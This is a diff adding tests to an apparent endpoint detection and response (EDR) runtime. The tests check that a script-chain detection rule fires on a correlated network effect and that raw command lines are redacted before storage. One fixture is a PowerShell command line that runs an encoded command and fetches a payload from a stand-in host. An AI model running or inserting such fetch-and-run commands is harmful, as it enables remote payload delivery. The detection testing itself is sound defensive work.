@@ -186,9 +186,11 @@ async function main() {
       processCreateTime100ns: String(fileTimeEpoch + BigInt(createTimeMs) * 10000n),
       parentCreateTime100ns: '0',
     })
+    const kernelEventStore = new EdrEventStore(join(storageRoot, 'kernel-processes', 'events'))
     const kernelRuntime = new EdrRuntime({
       store: new EdrStore(join(storageRoot, 'kernel-processes'), 3),
       storageRoot: join(storageRoot, 'kernel-processes'),
+      eventStore: kernelEventStore,
       processProvider: () => [],
       identityResolver: () => ({ signatureTrusted: false }),
     })
@@ -207,12 +209,31 @@ async function main() {
     ]))
     assert(reusedKernelStart.some((item) => item.processKey === '777:50000'), 'PID reuse was not represented as a new process instance')
     assert(!reusedKernelStart.some((item) => item.processKey === '777:40000'), 'PID reuse was correlated to the exited process instance')
+    const scriptStart = kernelRuntime.ingestTransportEvent(transportEvent(1, 778, 60_000, 4n, [
+      actorRecord(778, 60_000),
+      { type: 2, flags: 0, kind: 'image_path', value: 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe' },
+      { type: 3, flags: 0, kind: 'command_line', value: 'powershell.exe -EncodedCommand SECRETBASE64; iwr https://secret.example.test/payload' },
+    ]))
+    assert(!scriptStart.some((item) => item.ruleId === 'EDR-PROC-003'), 'kernel command line fired without a correlated effect')
+    const scriptEffect = kernelRuntime.ingestTransportEvent(transportEvent(7, 778, 60_000, 5n, [
+      actorRecord(778, 60_000),
+      { type: 8, flags: 0, kind: 'network_endpoint', remoteAddress: '203.0.113.30', remotePort: 443, direction: 2 },
+    ]))
+    assert(scriptEffect.some((item) => item.ruleId === 'EDR-PROC-003'), 'kernel command-line record did not feed the script-chain rule')
+    assert(kernelRuntime.getStatus().capabilities.some((item) => item.id === 'command_line_sensor' && item.state === 'active'),
+      'validated command-line sensor was not marked active')
     const mismatchedActor = actorRecord(777, 50_000)
     mismatchedActor.parentProcessId = 99
-    assert.equal(kernelRuntime.ingestTransportEvent(transportEvent(3, 777, 50_000, 4n, [mismatchedActor])).length, 0,
+    assert.equal(kernelRuntime.ingestTransportEvent(transportEvent(3, 777, 50_000, 6n, [mismatchedActor])).length, 0,
       'event with a mismatched actor parent was accepted')
     assert(kernelRuntime.getStatus().capabilities.some((item) =>
       item.id === 'event_transport' && item.state === 'degraded'), 'actor mismatch did not degrade transport health')
+    await kernelEventStore.flush()
+    const persistedKernelEvents = new EdrEventStore(join(storageRoot, 'kernel-processes', 'events')).replay()
+    const persistedText = JSON.stringify(persistedKernelEvents)
+    assert(!persistedText.includes('SECRETBASE64') && !persistedText.includes('secret.example.test'),
+      'raw command line was persisted in the EDR event store')
+    assert(persistedText.includes('commandLineSha256'), 'redacted command-line evidence digest was not persisted')
     process.stdout.write('EDR runtime tests passed.\n')
   } finally {
     rmSync(storageRoot, { recursive: true, force: true })
